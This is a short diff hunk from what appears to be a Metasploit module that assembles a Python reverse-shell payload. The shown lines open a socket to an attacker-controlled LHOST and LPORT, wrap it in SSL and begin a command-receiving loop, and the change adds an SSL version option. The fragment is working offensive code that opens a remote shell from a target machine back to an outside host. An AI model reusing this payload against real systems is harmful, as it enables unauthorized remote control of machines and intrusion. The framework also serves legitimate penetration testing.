@@ -54,7 +54,7 @@ module MetasploitModule
     cmd += "import socket,subprocess,os\n"
     cmd += "so=socket.socket(socket.AF_INET,socket.SOCK_STREAM)\n"
     cmd += "so.connect(('#{datastore['LHOST']}',#{datastore['LPORT']}))\n"
-    cmd += py_ssl_wrap_socket('so', 's')
+    cmd += py_ssl_wrap_socket('so', 's', ssl_version: datastore['SSLVersion'])
     # The actual IO
     cmd += "while True:\n"
     cmd += "\tdata=s.recv(1024)\n"
